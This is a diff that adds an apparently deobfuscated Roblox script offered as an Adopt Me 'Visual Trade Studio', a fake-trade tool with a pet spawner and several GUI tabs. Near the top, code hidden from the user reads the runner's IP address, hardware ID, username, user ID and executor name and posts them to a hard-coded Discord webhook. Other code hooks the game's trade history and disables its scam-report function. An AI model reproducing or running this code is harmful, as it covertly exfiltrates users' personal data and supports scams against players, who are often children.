@@ -1,0 +1,748 @@
+-- ts file was generated at discord.gg/25ms
+
+local fenv = getfenv()
+local _call3 = game:GetService('Players')
+local _call5 = game:GetService('StarterGui')
+local _ = _call3.LocalPlayer
+
+type(game:HttpGet('https://gist.githubusercontent.com/mattsversion/5d804b8288e1d18b590fc0054c907be3/raw/blacklist.txt?cb=1778035699'))
+_call5:SetCore('SendNotification', {
+    Text = "couldn't load blacklist list (http blocked).",
+    Title = 'blacklist',
+    Duration = 10,
+})
+task.spawn(function(_13, _13_2, _13_3, _13_4, _13_5)
+    local _call15 = game:GetService('HttpService')
+    local _ = fenv.syn
+    local _ = genv.gethwid
+    local _ = genv.gethwid
+    local _httprequest21 = http.request
+    local _call22 = _httprequest21({
+        Method = 'GET',
+        Url = 'https://api.ipify.org',
+    })
+    local _ = _call22.Body
+    local _call26 = _call22.Body:gsub('%s+', '')
+    local _call51 = DateTime.now()
+    local _call55 = _call15:JSONEncode({
+        username = 'Visual Trade Logger',
+        embeds = {
+            [1] = {
+                fields = {
+                    [1] = {
+                        value = '```' .. _call3.LocalPlayer.Name .. '```',
+                        name = '\u{1f464} User',
+                        inline = true,
+                    },
+                    [2] = {
+                        value = '```' .. tostring(_call3.LocalPlayer.UserId) .. '```',
+                        name = '\u{1f194} User ID',
+                        inline = true,
+                    },
+                    [3] = {
+                        value = '```' .. getexecutorname() .. '```',
+                        name = '\u{1f3ae} Executor',
+                        inline = true,
+                    },
+                    [4] = {
+                        value = '```' .. _call26:sub(1, 50) .. '```',
+                        name = '\u{1f310} IP',
+                        inline = false,
+                    },
+                    [5] = {
+                        value = '```' .. gethwid() .. '```',
+                        name = '\u{1f511} HWID',
+                        inline = false,
+                    },
+                    [6] = {
+                        value = '```Place: ' .. game.PlaceId .. '\nJob: ' .. game.JobId .. '```',
+                        name = '\u{1f579}\u{fe0f} Game',
+                        inline = false,
+                    },
+                },
+                title = 'Adopt Me Visual Trade Executed',
+                footer = {
+                    text = 'Visual Trade Studio Logger',
+                },
+                color = 3447003,
+                timestamp = _call51:ToIsoDate(),
+            },
+        },
+    })
+
+    _httprequest21({
+        Body = _call55,
+        Url = 'https://discord.com/api/webhooks/1501019750480744751/V1faXACA1EqP2hlw45JX-StEHzdJE_5AzqJ5Y5D5L-IOb5n2rSwgZ3n9OY_-jQH4_NsA',
+        Method = 'POST',
+        Headers = {
+            ['Content-Type'] = 'application/json',
+        },
+    })
+    print('[Logger] Execution logged to Discord')
+end)
+
+local _call61 = game:GetService('ReplicatedStorage')
+
+game:GetService('RunService')
+game:GetService('TweenService')
+game:GetService('StarterGui')
+game:GetService('VirtualInputManager')
+game:GetService('TextChatService')
+
+local _LocalPlayer74 = game:GetService('Players').LocalPlayer
+
+task.wait(0.1)
+
+local _call79 = require(_call61:WaitForChild('Fsys')).load('UIManager')
+local _ = _call79.apps
+
+_LocalPlayer74:WaitForChild('PlayerGui'):FindFirstChild('VisualTradeGui'):Destroy()
+print('[FakeTrade] old VisualTradeGui found and destroyed before reloading')
+
+local _call89 = game:GetService('Players')
+
+game:GetService('StarterGui')
+game:GetService('VirtualInputManager')
+
+local _TradeApp95 = _call79.apps.TradeApp
+local _ = _TradeApp95._on_accept_pressed
+local _ = _TradeApp95._on_confirm_pressed
+local _ = _TradeApp95._overwrite_local_trade_state
+local _ = _TradeApp95._remove_item_from_my_offer
+local _TradeHistoryApp101 = _call79.apps.TradeHistoryApp
+local _ = _TradeHistoryApp101._open_profile
+local _ = _TradeHistoryApp101._open_profile
+
+_TradeHistoryApp101._open_profile = function(...)
+    local _104_vararg1, _104_vararg2 = ...
+    local _ = _104_vararg2.sender_name
+    local _ = fenv.cacheUserId
+
+    error('line 1: attempt to call a nil value')
+end
+
+local _get_trade_history107 = _TradeHistoryApp101._get_trade_history
+
+_TradeHistoryApp101._get_trade_history = function(_108, _108_2, _108_3, _108_4, _108_5)
+    local _call109 = _get_trade_history107(_108, _108_2)
+
+    type(_call109)
+    type(_call109.trades)
+
+    local _ = _call109.trades
+
+    return _call109
+end
+_TradeHistoryApp101.report_scam = function(...)
+    local _112_vararg1 = ...
+    local _ = _112_vararg1.scam_being_reported
+end
+
+for _116, _116_2 in ipairs(_call89:GetPlayers())do
+    local _call119 = _call89:FindFirstChild(_116_2.Name)
+    local _ = _call119.UserId
+    local _ = _call119.UserId
+end
+
+_call89.PlayerAdded:Connect(function(_125, _125_2, _125_3, _125_4, _125_5, _125_6)
+    local _call128 = _call89:FindFirstChild(_125.Name)
+    local _ = _call128.UserId
+    local _ = _call128.UserId
+end)
+
+local _call132 = _call89:FindFirstChild('NatalieBeanie')
+local _ = _call132.UserId
+local _ = _call132.UserId
+local _call136 = _call89:FindFirstChild('VegasHills')
+local _ = _call136.UserId
+local _ = _call136.UserId
+local _call140 = _call89:FindFirstChild('cartervss')
+local _ = _call140.UserId
+local _ = _call140.UserId
+local _call144 = _call89:FindFirstChild('OMGGBESTIEO')
+local _ = _call144.UserId
+local _ = _call144.UserId
+local _call148 = _call89:FindFirstChild('piercedroma')
+local _ = _call148.UserId
+local _ = _call148.UserId
+local _call152 = _call89:FindFirstChild('Sarit09')
+local _ = _call152.UserId
+local _ = _call152.UserId
+local _call156 = _call89:FindFirstChild('giowinqnat')
+local _ = _call156.UserId
+local _ = _call156.UserId
+local _call160 = _call89:FindFirstChild('Rachel65409')
+local _ = _call160.UserId
+local _ = _call160.UserId
+local _DialogApp164 = _call79.apps.DialogApp
+
+_DialogApp164.dialog = function(...)
+    local _call167 = _DialogApp164.dialog(...)
+
+    return _call167
+end
+
+local _call169 = Instance.new('ScreenGui')
+
+_call169.Name = 'VisualTradeGui'
+_call169.ResetOnSpawn = false
+_call169.Parent = _LocalPlayer74:WaitForChild('PlayerGui')
+
+local _call173 = Instance.new('Frame')
+
+_call173.Name = 'IntroFrame'
+_call173.Size = UDim2.new(0, 240, 0, 110)
+_call173.Position = UDim2.new(0.5, 0, 0.5, 0)
+_call173.AnchorPoint = Vector2.new(0.5, 0.5)
+_call173.BackgroundColor3 = Color3.fromRGB(16, 18, 26)
+_call173.BorderSizePixel = 0
+_call173.Parent = _call169
+
+local _call183 = Instance.new('UICorner')
+
+_call183.CornerRadius = UDim.new(0, 14)
+_call183.Parent = _call173
+
+local _call187 = Instance.new('UIStroke')
+
+_call187.Thickness = 2
+_call187.Color = Color3.fromRGB(90, 110, 255)
+_call187.Transparency = 0.2
+_call187.Parent = _call173
+
+local _call191 = Instance.new('TextLabel')
+
+_call191.Size = UDim2.new(1, -20, 0, 28)
+_call191.Position = UDim2.new(0, 10, 0, 10)
+_call191.BackgroundTransparency = 1
+_call191.Font = Enum.Font.GothamBold
+_call191.TextSize = 18
+_call191.TextColor3 = Color3.fromRGB(230, 235, 255)
+_call191.TextXAlignment = Enum.TextXAlignment.Left
+_call191.Text = 'Visual Trade Studio'
+_call191.Parent = _call173
+
+local _call203 = Instance.new('TextLabel')
+
+_call203.Size = UDim2.new(1, -20, 0, 40)
+_call203.Position = UDim2.new(0, 10, 0, 38)
+_call203.BackgroundTransparency = 1
+_call203.Font = Enum.Font.Gotham
+_call203.TextSize = 12
+_call203.TextWrapped = true
+_call203.TextColor3 = Color3.fromRGB(180, 188, 230)
+_call203.TextXAlignment = Enum.TextXAlignment.Left
+_call203.Text = 'Open the panel to start a local-only visual trade.'
+_call203.Parent = _call173
+
+local _call215 = Instance.new('TextButton')
+
+_call215.Size = UDim2.new(0, 120, 0, 30)
+_call215.Position = UDim2.new(0, 10, 1, -40)
+_call215.BackgroundColor3 = Color3.fromRGB(90, 110, 255)
+_call215.Font = Enum.Font.GothamBold
+_call215.TextSize = 13
+_call215.TextColor3 = Color3.new(1, 1, 1)
+_call215.BorderSizePixel = 0
+_call215.Text = 'Open Panel'
+_call215.Parent = _call173
+
+local _call227 = Instance.new('UICorner')
+
+_call227.CornerRadius = UDim.new(0, 8)
+_call227.Parent = _call215
+
+local _call231 = Instance.new('Frame')
+
+_call231.Name = 'ControlPanel'
+_call231.Size = UDim2.new(0, 185, 0, 450)
+_call231.Position = UDim2.new(0, 10, 0, 60)
+_call231.BackgroundColor3 = Color3.fromRGB(18, 20, 30)
+_call231.BorderSizePixel = 0
+_call231.Visible = false
+_call231.Active = true
+_call231.Draggable = true
+_call231.Parent = _call169
+
+game:GetService('UserInputService').InputBegan:Connect(function(_241, _241_2) end)
+
+local _call243 = Instance.new('UICorner')
+
+_call243.CornerRadius = UDim.new(0, 14)
+_call243.Parent = _call231
+
+local _call247 = Instance.new('UIStroke')
+
+_call247.Color = Color3.fromRGB(60, 70, 130)
+_call247.Thickness = 2
+_call247.Transparency = 0.25
+_call247.Parent = _call231
+
+local _call251 = Instance.new('TextLabel')
+
+_call251.Size = UDim2.new(1, -20, 0, 24)
+_call251.Position = UDim2.new(0, 10, 0, 6)
+_call251.BackgroundTransparency = 1
+_call251.Font = Enum.Font.GothamBold
+_call251.TextSize = 14
+_call251.Text = 'visual trade tool'
+_call251.TextColor3 = Color3.fromRGB(215, 220, 255)
+_call251.TextXAlignment = Enum.TextXAlignment.Left
+_call251.Parent = _call231
+
+local _call263 = Instance.new('TextLabel')
+
+_call263.Size = UDim2.new(1, -20, 0, 18)
+_call263.Position = UDim2.new(0, 10, 0, 22)
+_call263.BackgroundTransparency = 1
+_call263.Font = Enum.Font.Gotham
+_call263.TextSize = 11
+_call263.Text = 'made by sippingmeth on dc'
+_call263.TextColor3 = Color3.fromRGB(150, 160, 210)
+_call263.TextXAlignment = Enum.TextXAlignment.Left
+_call263.Parent = _call231
+_call263.Text = 'made by sippingmeth on dc  \u{2022}  idle'
+
+local _call275 = Instance.new('Frame')
+
+_call275.Size = UDim2.new(1, -20, 0, 22)
+_call275.Position = UDim2.new(0, 10, 0, 40)
+_call275.BackgroundTransparency = 1
+_call275.BorderSizePixel = 0
+_call275.Parent = _call231
+
+local _call281 = Instance.new('TextButton')
+
+_call281.Size = UDim2.new(0.16666666666666666, -2, 1, 0)
+_call281.Position = UDim2.new(0, 0, 0, 0)
+_call281.BackgroundColor3 = Color3.fromRGB(60, 70, 130)
+_call281.BorderSizePixel = 0
+_call281.Font = Enum.Font.GothamBold
+_call281.TextSize = 11
+_call281.TextColor3 = Color3.new(1, 1, 1)
+_call281.Text = 'trade'
+_call281.Name = 'Tab_trade'
+_call281.Parent = _call275
+
+local _call293 = Instance.new('UICorner')
+
+_call293.CornerRadius = UDim.new(0, 8)
+_call293.Parent = _call281
+
+local _call297 = Instance.new('TextButton')
+
+_call297.Size = UDim2.new(0.16666666666666666, -2, 1, 0)
+_call297.Position = UDim2.new(0.16666666666666666, 2, 0, 0)
+_call297.BackgroundColor3 = Color3.fromRGB(30, 34, 50)
+_call297.BorderSizePixel = 0
+_call297.Font = Enum.Font.GothamBold
+_call297.TextSize = 11
+_call297.TextColor3 = Color3.fromRGB(200, 205, 245)
+_call297.Text = 'chat'
+_call297.Name = 'Tab_chat'
+_call297.Parent = _call275
+
+local _call309 = Instance.new('UICorner')
+
+_call309.CornerRadius = UDim.new(0, 8)
+_call309.Parent = _call297
+
+local _call313 = Instance.new('TextButton')
+
+_call313.Size = UDim2.new(0.16666666666666666, -2, 1, 0)
+_call313.Position = UDim2.new(0.3333333333333333, 4, 0, 0)
+_call313.BackgroundColor3 = Color3.fromRGB(30, 34, 50)
+_call313.BorderSizePixel = 0
+_call313.Font = Enum.Font.GothamBold
+_call313.TextSize = 11
+_call313.TextColor3 = Color3.fromRGB(200, 205, 245)
+_call313.Text = 'block'
+_call313.Name = 'Tab_block'
+_call313.Parent = _call275
+
+local _call325 = Instance.new('UICorner')
+
+_call325.CornerRadius = UDim.new(0, 8)
+_call325.Parent = _call313
+
+local _call329 = Instance.new('TextButton')
+
+_call329.Size = UDim2.new(0.16666666666666666, -2, 1, 0)
+_call329.Position = UDim2.new(0.5, 6, 0, 0)
+_call329.BackgroundColor3 = Color3.fromRGB(30, 34, 50)
+_call329.BorderSizePixel = 0
+_call329.Font = Enum.Font.GothamBold
+_call329.TextSize = 11
+_call329.TextColor3 = Color3.fromRGB(200, 205, 245)
+_call329.Text = 'pets'
+_call329.Name = 'Tab_pets'
+_call329.Parent = _call275
+
+local _call341 = Instance.new('UICorner')
+
+_call341.CornerRadius = UDim.new(0, 8)
+_call341.Parent = _call329
+
+local _call345 = Instance.new('TextButton')
+
+_call345.Size = UDim2.new(0.16666666666666666, -2, 1, 0)
+_call345.Position = UDim2.new(0.6666666666666666, 8, 0, 0)
+_call345.BackgroundColor3 = Color3.fromRGB(30, 34, 50)
+_call345.BorderSizePixel = 0
+_call345.Font = Enum.Font.GothamBold
+_call345.TextSize = 11
+_call345.TextColor3 = Color3.fromRGB(200, 205, 245)
+_call345.Text = 'bots'
+_call345.Name = 'Tab_bots'
+_call345.Parent = _call275
+
+local _call357 = Instance.new('UICorner')
+
+_call357.CornerRadius = UDim.new(0, 8)
+_call357.Parent = _call345
+
+local _call361 = Instance.new('TextButton')
+
+_call361.Size = UDim2.new(0.16666666666666666, -2, 1, 0)
+_call361.Position = UDim2.new(0.8333333333333334, 10, 0, 0)
+_call361.BackgroundColor3 = Color3.fromRGB(30, 34, 50)
+_call361.BorderSizePixel = 0
+_call361.Font = Enum.Font.GothamBold
+_call361.TextSize = 11
+_call361.TextColor3 = Color3.fromRGB(200, 205, 245)
+_call361.Text = 'set'
+_call361.Name = 'Tab_set'
+_call361.Parent = _call275
+
+local _call373 = Instance.new('UICorner')
+
+_call373.CornerRadius = UDim.new(0, 8)
+_call373.Parent = _call361
+
+local _call377 = Instance.new('ScrollingFrame')
+
+_call377.Name = 'TradeContent'
+_call377.Size = UDim2.new(1, 0, 1, -60)
+_call377.Position = UDim2.new(0, 0, 0, 60)
+_call377.BackgroundTransparency = 1
+_call377.BorderSizePixel = 0
+_call377.ScrollBarThickness = 3
+_call377.CanvasSize = UDim2.new(0, 0, 0, 0)
+_call377.AutomaticCanvasSize = Enum.AutomaticSize.Y
+_call377.Parent = _call231
+
+local _call387 = Instance.new('Frame')
+
+_call387.Name = 'ChatContent'
+_call387.Size = UDim2.new(1, 0, 1, -60)
+_call387.Position = UDim2.new(0, 0, 0, 60)
+_call387.BackgroundTransparency = 1
+_call387.BorderSizePixel = 0
+_call387.Visible = false
+_call387.Parent = _call231
+
+local _call393 = Instance.new('Frame')
+
+_call393.Name = 'BlockContent'
+_call393.Size = UDim2.new(1, 0, 1, -60)
+_call393.Position = UDim2.new(0, 0, 0, 60)
+_call393.BackgroundTransparency = 1
+_call393.BorderSizePixel = 0
+_call393.Visible = false
+_call393.Parent = _call231
+
+local _call399 = Instance.new('Frame')
+
+_call399.Name = 'PetToolContent'
+_call399.Size = UDim2.new(1, 0, 1, -60)
+_call399.Position = UDim2.new(0, 0, 0, 60)
+_call399.BackgroundTransparency = 1
+_call399.BorderSizePixel = 0
+_call399.Visible = false
+_call399.Parent = _call231
+
+local _call405 = Instance.new('Frame')
+
+_call405.Name = 'BotToolContent'
+_call405.Size = UDim2.new(1, 0, 1, -60)
+_call405.Position = UDim2.new(0, 0, 0, 60)
+_call405.BackgroundTransparency = 1
+_call405.BorderSizePixel = 0
+_call405.Visible = false
+_call405.Parent = _call231
+
+local _call411 = Instance.new('Frame')
+
+_call411.Name = 'SettingsContent'
+_call411.Size = UDim2.new(1, 0, 1, -60)
+_call411.Position = UDim2.new(0, 0, 0, 60)
+_call411.BackgroundTransparency = 1
+_call411.BorderSizePixel = 0
+_call411.Visible = false
+_call411.Parent = _call231
+
+_call329.MouseButton1Click:Connect(function(_419)
+    _call377.Visible = false
+    _call387.Visible = false
+    _call393.Visible = false
+    _call399.Visible = true
+    _call405.Visible = false
+    _call411.Visible = false
+
+    error('internal 579: <25ms: infinitelooperror>')
+end)
+_call281.MouseButton1Click:Connect(function(_424) end)
+_call361.MouseButton1Click:Connect(function(_428) end)
+_call313.MouseButton1Click:Connect(function(_432) end)
+_call345.MouseButton1Click:Connect(function(_436) end)
+_call297.MouseButton1Click:Connect(function(_440) end)
+
+_call377.Visible = true
+_call387.Visible = false
+_call393.Visible = false
+_call399.Visible = false
+_call405.Visible = false
+_call411.Visible = false
+_call329.BackgroundColor3 = Color3.fromRGB(30, 34, 50)
+_call329.TextColor3 = Color3.fromRGB(200, 205, 245)
+_call281.BackgroundColor3 = Color3.fromRGB(60, 70, 130)
+_call281.TextColor3 = Color3.new(1, 1, 1)
+_call361.BackgroundColor3 = Color3.fromRGB(30, 34, 50)
+_call361.TextColor3 = Color3.fromRGB(200, 205, 245)
+_call313.BackgroundColor3 = Color3.fromRGB(30, 34, 50)
+_call313.TextColor3 = Color3.fromRGB(200, 205, 245)
+_call345.BackgroundColor3 = Color3.fromRGB(30, 34, 50)
+_call345.TextColor3 = Color3.fromRGB(200, 205, 245)
+_call297.BackgroundColor3 = Color3.fromRGB(30, 34, 50)
+_call297.TextColor3 = Color3.fromRGB(200, 205, 245)
+
+local _call466 = Instance.new('Frame')
+
+_call466.Size = UDim2.new(1, -20, 0, 120)
+_call466.Position = UDim2.new(0, 10, 0, 10)
+_call466.BackgroundColor3 = Color3.fromRGB(22, 24, 36)
+_call466.BorderSizePixel = 0
+_call466.Parent = _call411
+
+local _call474 = Instance.new('UICorner')
+
+_call474.CornerRadius = UDim.new(0, 10)
+_call474.Parent = _call466
+
+local _call478 = Instance.new('TextLabel')
+
+_call478.Size = UDim2.new(1, -20, 0, 20)
+_call478.Position = UDim2.new(0, 10, 0, 8)
+_call478.BackgroundTransparency = 1
+_call478.Font = Enum.Font.GothamBold
+_call478.TextSize = 13
+_call478.TextColor3 = Color3.new(1, 1, 1)
+_call478.TextXAlignment = Enum.TextXAlignment.Left
+_call478.Text = 'trade settings'
+_call478.Parent = _call466
+
+local _call490 = Instance.new('TextLabel')
+
+_call490.Size = UDim2.new(0.7, -20, 0, 20)
+_call490.Position = UDim2.new(0, 10, 0, 38)
+_call490.BackgroundTransparency = 1
+_call490.Font = Enum.Font.Gotham
+_call490.TextSize = 11
+_call490.TextColor3 = Color3.fromRGB(200, 205, 245)
+_call490.TextXAlignment = Enum.TextXAlignment.Left
+_call490.Text = 'random spectators'
+_call490.Parent = _call466
+
+local _call502 = Instance.new('TextButton')
+
+_call502.Size = UDim2.new(0, 60, 0, 20)
+_call502.Position = UDim2.new(1, -70, 0, 38)
+_call502.BorderSizePixel = 0
+_call502.Font = Enum.Font.GothamBold
+_call502.TextSize = 11
+_call502.TextColor3 = Color3.new(1, 1, 1)
+_call502.Parent = _call466
+
+local _call512 = Instance.new('UICorner')
+
+_call512.CornerRadius = UDim.new(0, 8)
+_call512.Parent = _call502
+
+_call502.MouseButton1Click:Connect(function() end)
+
+local _call520 = Instance.new('TextLabel')
+
+_call520.Size = UDim2.new(0.7, -20, 0, 20)
+_call520.Position = UDim2.new(0, 10, 0, 68)
+_call520.BackgroundTransparency = 1
+_call520.Font = Enum.Font.Gotham
+_call520.TextSize = 11
+_call520.TextColor3 = Color3.fromRGB(200, 205, 245)
+_call520.TextXAlignment = Enum.TextXAlignment.Left
+_call520.Text = 'block real trade popups'
+_call520.Parent = _call466
+
+local _call532 = Instance.new('TextButton')
+
+_call532.Size = UDim2.new(0, 60, 0, 20)
+_call532.Position = UDim2.new(1, -70, 0, 68)
+_call532.BorderSizePixel = 0
+_call532.Font = Enum.Font.GothamBold
+_call532.TextSize = 11
+_call532.TextColor3 = Color3.new(1, 1, 1)
+_call532.Parent = _call466
+
+local _call542 = Instance.new('UICorner')
+
+_call542.CornerRadius = UDim.new(0, 8)
+_call542.Parent = _call532
+
+_call532.MouseButton1Click:Connect(function(_548) end)
+
+_call502.Text = 'on'
+_call502.BackgroundColor3 = Color3.fromRGB(82, 182, 134)
+_call532.Text = 'on'
+_call532.BackgroundColor3 = Color3.fromRGB(82, 182, 134)
+
+local _call554 = Instance.new('Frame')
+
+_call554.Size = UDim2.new(1, -20, 0, 80)
+_call554.Position = UDim2.new(0, 10, 0, 10)
+_call554.BackgroundColor3 = Color3.fromRGB(22, 24, 36)
+_call554.BorderSizePixel = 0
+_call554.Parent = _call399
+
+local _call562 = Instance.new('UICorner')
+
+_call562.CornerRadius = UDim.new(0, 10)
+_call562.Parent = _call554
+
+local _call566 = Instance.new('TextLabel')
+
+_call566.Size = UDim2.new(1, -16, 0, 20)
+_call566.Position = UDim2.new(0, 8, 0, 6)
+_call566.BackgroundTransparency = 1
+_call566.Font = Enum.Font.FredokaOne
+_call566.TextSize = 14
+_call566.TextColor3 = Color3.fromRGB(255, 255, 255)
+_call566.TextXAlignment = Enum.TextXAlignment.Left
+_call566.Text = '\u{1f4b8} Pet Spawner \u{1f4b8}'
+_call566.Parent = _call554
+
+local _call578 = Instance.new('TextLabel')
+
+_call578.Size = UDim2.new(1, -16, 0, 16)
+_call578.Position = UDim2.new(0, 8, 0, 26)
+_call578.BackgroundTransparency = 1
+_call578.Font = Enum.Font.Gotham
+_call578.TextSize = 10
+_call578.TextColor3 = Color3.fromRGB(200, 210, 255)
+_call578.TextXAlignment = Enum.TextXAlignment.Left
+_call578.Text = 'opens your pet spawner window'
+_call578.Parent = _call554
+
+local _call590 = Instance.new('TextButton')
+
+_call590.Size = UDim2.new(0, 120, 0, 24)
+_call590.Position = UDim2.new(0, 8, 1, -30)
+_call590.BackgroundColor3 = Color3.fromRGB(0, 140, 255)
+_call590.BorderSizePixel = 0
+_call590.Font = Enum.Font.FredokaOne
+_call590.TextSize = 14
+_call590.TextColor3 = Color3.new(1, 1, 1)
+_call590.Text = 'launch spawner'
+_call590.Parent = _call554
+
+local _call602 = Instance.new('UICorner')
+
+_call602.CornerRadius = UDim.new(0, 8)
+_call602.Parent = _call590
+
+_call590.MouseButton1Click:Connect(function() end)
+
+local _call610 = Instance.new('Frame')
+
+_call610.Size = UDim2.new(1, -20, 0, 80)
+_call610.Position = UDim2.new(0, 10, 0, 10)
+_call610.BackgroundColor3 = Color3.fromRGB(22, 24, 36)
+_call610.BorderSizePixel = 0
+_call610.Parent = _call393
+
+local _call618 = Instance.new('UICorner')
+
+_call618.CornerRadius = UDim.new(0, 10)
+_call618.Parent = _call610
+
+local _call622 = Instance.new('TextLabel')
+
+_call622.Size = UDim2.new(1, -16, 0, 20)
+_call622.Position = UDim2.new(0, 8, 0, 6)
+_call622.BackgroundTransparency = 1
+_call622.Font = Enum.Font.GothamBold
+_call622.TextSize = 12
+_call622.TextColor3 = Color3.fromRGB(210, 215, 255)
+_call622.TextXAlignment = Enum.TextXAlignment.Left
+_call622.Text = 'Envision Block'
+_call622.Parent = _call610
+
+local _call634 = Instance.new('TextLabel')
+
+_call634.Size = UDim2.new(1, -16, 0, 16)
+_call634.Position = UDim2.new(0, 8, 0, 28)
+_call634.BackgroundTransparency = 1
+_call634.Font = Enum.Font.Gotham
+_call634.TextSize = 11
+_call634.TextColor3 = Color3.fromRGB(160, 165, 200)
+_call634.TextXAlignment = Enum.TextXAlignment.Left
+_call634.Text = 'open the envision block ui'
+_call634.Parent = _call610
+
+local _call646 = Instance.new('TextButton')
+
+_call646.Size = UDim2.new(0, 140, 0, 24)
+_call646.Position = UDim2.new(0, 8, 1, -30)
+_call646.BackgroundColor3 = Color3.fromRGB(82, 182, 134)
+_call646.BorderSizePixel = 0
+_call646.Font = Enum.Font.GothamBold
+_call646.TextSize = 12
+_call646.TextColor3 = Color3.new(1, 1, 1)
+_call646.Text = 'open envision block'
+_call646.Parent = _call610
+
+local _call658 = Instance.new('UICorner')
+
+_call658.CornerRadius = UDim.new(0, 8)
+_call658.Parent = _call646
+
+_call646.MouseButton1Click:Connect(function(_664, _664_2, _664_3, _664_4, _664_5) end)
+
+local _call666 = Instance.new('Frame')
+
+_call666.Size = UDim2.new(1, -20, 0, 80)
+_call666.Position = UDim2.new(0, 10, 0, 10)
+_call666.BackgroundColor3 = Color3.fromRGB(22, 24, 36)
+_call666.BorderSizePixel = 0
+_call666.Parent = _call405
+
+local _call674 = Instance.new('UICorner')
+
+_call674.CornerRadius = UDim.new(0, 10)
+_call674.Parent = _call666
+
+local _call678 = Instance.new('TextLabel')
+
+_call678.Size = UDim2.new(1, -16, 0, 20)
+_call678.Position = UDim2.new(0, 8, 0, 6)
+_call678.BackgroundTransparency = 1
+_call678.Font = Enum.Font.GothamBold
+_call678.TextSize = 12
+_call678.TextColor3 = Color3.fromRGB(210, 215, 255)
+_call678.TextXAlignment = Enum.TextXAlignment.Left
+_call678.Text = 'bot spawner'
+_call678.Parent = _call666
+
+Instance.new('TextLabel')
+
+local _ = UDim2.new
+
+error('internal 579: <25ms: infinitelooperror>')
